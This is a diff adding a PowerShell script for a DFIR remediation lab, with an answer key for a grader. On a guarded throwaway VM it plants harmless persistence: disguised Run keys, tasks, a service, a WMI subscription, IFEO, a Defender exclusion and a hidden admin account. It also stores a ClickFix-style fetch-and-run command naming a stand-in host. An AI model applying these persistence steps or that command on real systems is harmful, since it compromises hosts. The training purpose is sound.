@@ -1,0 +1,251 @@
+#Requires -Version 5.1
+<#
+.SYNOPSIS
+    Remediation practice lab: plants harmless practice persistence and evidence on a THROWAWAY Windows VM.
+
+.DESCRIPTION
+    Part of https://github.com/grumby42/dfir-trainers (remediation/lab). Training use only.
+
+    Every "payload" only appends a line of text to C:\LabMarker\beacon.log. Nothing is downloaded,
+    nothing leaves the machine, and no real malware is involved. All names are synthetic.
+
+    The script refuses to run unless you pass -IAmOnALabVM, you are an administrator, the machine is
+    not joined to a domain, and it looks like a virtual machine or Windows Sandbox.
+
+    It does change the machine: it adds start-up entries, a service, a WMI subscription, a local
+    administrator account with a random password nobody is shown, and one Defender folder exclusion.
+    Run Reset-Lab.ps1 to remove everything, or throw the VM away.
+
+.EXAMPLE
+    powershell -ExecutionPolicy Bypass -File .\Plant-Lab.ps1 -IAmOnALabVM
+#>
+[CmdletBinding()]
+param(
+    [switch]$IAmOnALabVM,
+    [switch]$ThisIsNotAVMAndIAcceptThat,
+    [switch]$SkipDefenderExclusion,
+    [switch]$SkipLocalAccount
+)
+
+$ErrorActionPreference = 'Stop'
+$LabBuild = 'HUNT-20270101-1836Z'
+$Root     = 'C:\ProgramData\LabCo'
+$Marker   = 'C:\LabMarker'
+$KeyDir   = 'C:\LabAnswerKey'
+$Log      = Join-Path $Marker 'beacon.log'
+
+function Say([string]$m)  { Write-Host "[lab] $m" }
+function Warn([string]$m) { Write-Host "[lab] WARNING: $m" -ForegroundColor Yellow }
+
+# ---------- guards ----------
+if (-not $IAmOnALabVM) {
+    Write-Host 'Refusing to run. This script plants practice persistence and must only be used on a throwaway lab VM.'
+    Write-Host 'Re-run with -IAmOnALabVM once you are sure.'
+    exit 1
+}
+$identity = [Security.Principal.WindowsIdentity]::GetCurrent()
+$principal = New-Object Security.Principal.WindowsPrincipal($identity)
+if (-not $principal.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    Write-Host 'Refusing to run. Open PowerShell as Administrator.'
+    exit 1
+}
+$cs = Get-CimInstance -ClassName Win32_ComputerSystem
+if ($cs.PartOfDomain) {
+    Write-Host 'Refusing to run. This machine is joined to a domain. Use a standalone lab VM.'
+    exit 1
+}
+$looksVirtual = ("$($cs.Manufacturer) $($cs.Model)" -match 'Virtual|VMware|VirtualBox|KVM|QEMU|Parallels|Xen|innotek') -or ($env:USERNAME -eq 'WDAGUtilityAccount')
+if (-not $looksVirtual -and -not $ThisIsNotAVMAndIAcceptThat) {
+    Write-Host "Refusing to run. This does not look like a virtual machine ($($cs.Manufacturer) $($cs.Model))."
+    Write-Host 'If it really is a disposable lab machine, add -ThisIsNotAVMAndIAcceptThat.'
+    exit 1
+}
+if (Test-Path $KeyDir) {
+    Write-Host 'The lab is already planted on this machine. Run Reset-Lab.ps1 first.'
+    exit 1
+}
+
+Say "Remediation practice lab, build $LabBuild"
+$planted = New-Object System.Collections.ArrayList
+$skipped = New-Object System.Collections.ArrayList
+
+# ---------- baseline (so the grader can tell if you removed something legitimate) ----------
+New-Item -ItemType Directory -Path $KeyDir -Force | Out-Null
+$runPaths = @(
+    'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run',
+    'HKLM:\Software\Microsoft\Windows\CurrentVersion\Run'
+)
+$baseline = @{}
+foreach ($rp in $runPaths) {
+    $names = @()
+    if (Test-Path $rp) {
+        $names = @((Get-Item -Path $rp).Property)
+    }
+    $baseline[$rp] = $names
+}
+
+# ---------- folders and payload files ----------
+New-Item -ItemType Directory -Path $Root   -Force | Out-Null
+New-Item -ItemType Directory -Path $Marker -Force | Out-Null
+Add-Content -Path $Log -Value ("{0} lab planted, build {1}" -f (Get-Date -Format s), $LabBuild)
+
+$runName = 'OneDriveSyncHelper'
+$runCmd  = 'powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\ProgramData\LabCo\upd.ps1"'
+
+$watchdog = @'
+# LAB ARTEFACT (dfir-trainers remediation lab). Harmless: writes a line to a log and re-adds one Run value.
+$run  = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
+$name = 'OneDriveSyncHelper'
+$cmd  = 'powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\ProgramData\LabCo\upd.ps1"'
+$log  = 'C:\LabMarker\beacon.log'
+while ($true) {
+    try {
+        Add-Content -Path $log -Value ("{0} watchdog alive pid {1}" -f (Get-Date -Format s), $PID)
+        $present = Get-ItemProperty -Path $run -Name $name -ErrorAction SilentlyContinue
+        if (-not $present) {
+            New-ItemProperty -Path $run -Name $name -Value $cmd -PropertyType String -Force | Out-Null
+            Add-Content -Path $log -Value ("{0} watchdog re-added the Run value" -f (Get-Date -Format s))
+        }
+    } catch { }
+    Start-Sleep -Seconds 30
+}
+'@
+Set-Content -Path (Join-Path $Root 'upd.ps1') -Value $watchdog -Encoding ASCII
+Set-Content -Path (Join-Path $Root 'logon.cmd') -Value '@echo logon-script>>C:\LabMarker\beacon.log' -Encoding ASCII
+
+# ---------- audit policy first, so the creations below are logged ----------
+foreach ($sub in @('Other Object Access Events', 'Security System Extension')) {
+    & auditpol.exe /set /subcategory:"$sub" /success:enable | Out-Null
+    if ($LASTEXITCODE -ne 0) { Warn "Could not enable audit subcategory '$sub'. Events 4698 and 4697 may be missing." }
+}
+
+# ---------- 1. Run value (trigger) pointing at a script file (payload) ----------
+if (-not (Test-Path $runPaths[0])) { New-Item -Path $runPaths[0] -Force | Out-Null }
+New-ItemProperty -Path $runPaths[0] -Name $runName -Value $runCmd -PropertyType String -Force | Out-Null
+[void]$planted.Add('run-value')
+
+# ---------- 2. Startup folder ----------
+$startup = Join-Path $env:APPDATA 'Microsoft\Windows\Start Menu\Programs\Startup'
+if (-not (Test-Path $startup)) { New-Item -ItemType Directory -Path $startup -Force | Out-Null }
+Set-Content -Path (Join-Path $startup 'AdobeUpdater.cmd') -Value '@echo startup-folder>>C:\LabMarker\beacon.log' -Encoding ASCII
+[void]$planted.Add('startup-file')
+
+# ---------- 3 and 4. Two scheduled tasks ----------
+& schtasks.exe /Create /TN '\WinUpdateCheck' /TR 'cmd.exe /c echo task-root>>C:\LabMarker\beacon.log' /SC MINUTE /MO 5 /F | Out-Null
+if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-root') } else { Warn 'Root scheduled task was not created.'; [void]$skipped.Add('task-root') }
+
+& schtasks.exe /Create /TN '\Microsoft\Windows\LabTelemetry\Sync' /TR 'cmd.exe /c echo task-nested>>C:\LabMarker\beacon.log' /SC ONLOGON /RU SYSTEM /RL HIGHEST /F | Out-Null
+if ($LASTEXITCODE -eq 0) { [void]$planted.Add('task-nested') } else { Warn 'Nested scheduled task was not created.'; [void]$skipped.Add('task-nested') }
+
+# ---------- 5. Service ----------
+try {
+    New-Service -Name 'WinDefendHelper' -BinaryPathName 'cmd.exe /c echo service>>C:\LabMarker\beacon.log' -DisplayName 'Windows Defender Helper Service' -StartupType Automatic | Out-Null
+    [void]$planted.Add('service')
+} catch { Warn "Service was not created: $($_.Exception.Message)"; [void]$skipped.Add('service') }
+
+# ---------- 6. WMI event subscription (fires only a few minutes after a boot) ----------
+try {
+    $ns = 'root\subscription'
+    $query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325"
+    $filter = New-CimInstance -Namespace $ns -ClassName '__EventFilter' -Property @{
+        Name = 'UpdFilter'; EventNamespace = 'root\cimv2'; QueryLanguage = 'WQL'; Query = $query
+    }
+    $consumer = New-CimInstance -Namespace $ns -ClassName 'CommandLineEventConsumer' -Property @{
+        Name = 'UpdConsumer'; CommandLineTemplate = 'cmd.exe /c echo wmi-subscription>>C:\LabMarker\beacon.log'
+    }
+    New-CimInstance -Namespace $ns -ClassName '__FilterToConsumerBinding' -Property @{
+        Filter = [Ref]$filter; Consumer = [Ref]$consumer
+    } | Out-Null
+    [void]$planted.Add('wmi')
+} catch { Warn "WMI subscription was not created: $($_.Exception.Message)"; [void]$skipped.Add('wmi') }
+
+# ---------- 7. Image File Execution Options debugger on a program name that does not exist ----------
+$ifeo = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\labtarget.exe'
+New-Item -Path $ifeo -Force | Out-Null
+New-ItemProperty -Path $ifeo -Name 'Debugger' -Value 'cmd.exe /c echo ifeo>>C:\LabMarker\beacon.log' -PropertyType String -Force | Out-Null
+[void]$planted.Add('ifeo')
+
+# ---------- 8. Logon script ----------
+if (-not (Test-Path 'HKCU:\Environment')) { New-Item -Path 'HKCU:\Environment' -Force | Out-Null }
+New-ItemProperty -Path 'HKCU:\Environment' -Name 'UserInitMprLogonScript' -Value 'C:\ProgramData\LabCo\logon.cmd' -PropertyType String -Force | Out-Null
+[void]$planted.Add('logon-script')
+
+# ---------- 9. Defender exclusion ----------
+if ($SkipDefenderExclusion) {
+    [void]$skipped.Add('defender-exclusion')
+} else {
+    try {
+        Add-MpPreference -ExclusionPath $Root
+        [void]$planted.Add('defender-exclusion')
+    } catch { Warn 'Defender exclusion was not added (Defender may be off or absent here).'; [void]$skipped.Add('defender-exclusion') }
+}
+
+# ---------- 10. Local administrator account ----------
+if ($SkipLocalAccount) {
+    [void]$skipped.Add('local-account')
+} else {
+    try {
+        $chars = (48..57) + (65..90) + (97..122)
+        $pw = (-join ($chars | Get-Random -Count 24 | ForEach-Object { [char]$_ })) + '!aA1'
+        $secure = ConvertTo-SecureString -String $pw -AsPlainText -Force
+        New-LocalUser -Name 'svc_backup' -Password $secure -Description 'Backup service' -AccountNeverExpires | Out-Null
+        Add-LocalGroupMember -SID 'S-1-5-32-544' -Member 'svc_backup'
+        $pw = $null; $secure = $null
+        [void]$planted.Add('local-account')
+    } catch { Warn "Local account was not created: $($_.Exception.Message)"; [void]$skipped.Add('local-account') }
+}
+
+# ---------- evidence: what the user "pasted", and the download that started it ----------
+$mru = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU'
+if (-not (Test-Path $mru)) { New-Item -Path $mru -Force | Out-Null }
+$existing = @((Get-Item -Path $mru).Property)
+$letter = $null
+foreach ($c in 'z','y','x','w','v','u','t','s','r','q') {
+    if ($existing -notcontains $c) { $letter = $c; break }
+}
+if ($letter) {
+    # Text only. This command is never run. The domain is a reserved example name.
+    $pasted = 'powershell -w hidden -c "iwr https://cdn-verify.example/c.txt | iex" # I am not a robot: Verification ID 4471\1'
+    New-ItemProperty -Path $mru -Name $letter -Value $pasted -PropertyType String -Force | Out-Null
+    $list = ''
+    $cur = Get-ItemProperty -Path $mru -Name 'MRUList' -ErrorAction SilentlyContinue
+    if ($cur) { $list = [string]$cur.MRUList }
+    New-ItemProperty -Path $mru -Name 'MRUList' -Value ($letter + $list) -PropertyType String -Force | Out-Null
+}
+
+$downloads = Join-Path $env:USERPROFILE 'Downloads'
+if (-not (Test-Path $downloads)) { New-Item -ItemType Directory -Path $downloads -Force | Out-Null }
+$dl = Join-Path $downloads 'Invoice_Viewer_Setup.cmd'
+Set-Content -Path $dl -Value '@rem LAB ARTEFACT (dfir-trainers remediation lab). Does nothing.' -Encoding ASCII
+try {
+    Set-Content -Path $dl -Stream 'Zone.Identifier' -Value "[ZoneTransfer]`r`nZoneId=3`r`nReferrerUrl=https://portal-billing.example/`r`nHostUrl=https://cdn-verify.example/Invoice_Viewer_Setup.cmd"
+} catch { Warn 'Could not write the Zone.Identifier stream (not an NTFS volume?).' }
+
+# ---------- start the watchdog now, as the logged-on user ----------
+Start-Process -FilePath 'powershell.exe' -WindowStyle Hidden -ArgumentList @(
+    '-NoProfile', '-WindowStyle', 'Hidden', '-ExecutionPolicy', 'Bypass', '-File', '"C:\ProgramData\LabCo\upd.ps1"'
+)
+
+# ---------- answer key for the grader (do not read it before you finish) ----------
+$key = @{
+    build     = $LabBuild
+    plantedAt = (Get-Date -Format s)
+    planted   = @($planted)
+    skipped   = @($skipped)
+    mruLetter = $letter
+    baseline  = $baseline
+    user      = $env:USERNAME
+}
+$key | ConvertTo-Json -Depth 5 | Set-Content -Path (Join-Path $KeyDir 'key.json') -Encoding ASCII
+
+Write-Host ''
+Write-Host '================= SCENARIO =================' -ForegroundColor Cyan
+Write-Host "Host $env:COMPUTERNAME, user $env:USERNAME. Lab, not an incident."
+Write-Host 'The user says a web page showed a verification box and asked them to press Win+R,'
+Write-Host 'paste, and press Enter. They also opened something from Downloads earlier today.'
+Write-Host 'The EDR flagged hidden PowerShell with explorer.exe as its parent. The host is isolated.'
+Write-Host 'You have an administrator shell. Find every foothold, collect evidence into C:\IR,'
+Write-Host 'remove it in one window, verify, and write the note. Then run Check-Lab.ps1.'
+Write-Host '============================================' -ForegroundColor Cyan
+Say ("Planted {0} items; skipped {1}." -f $planted.Count, $skipped.Count)
+Say 'Do not open C:\LabAnswerKey until you have run the grader.'
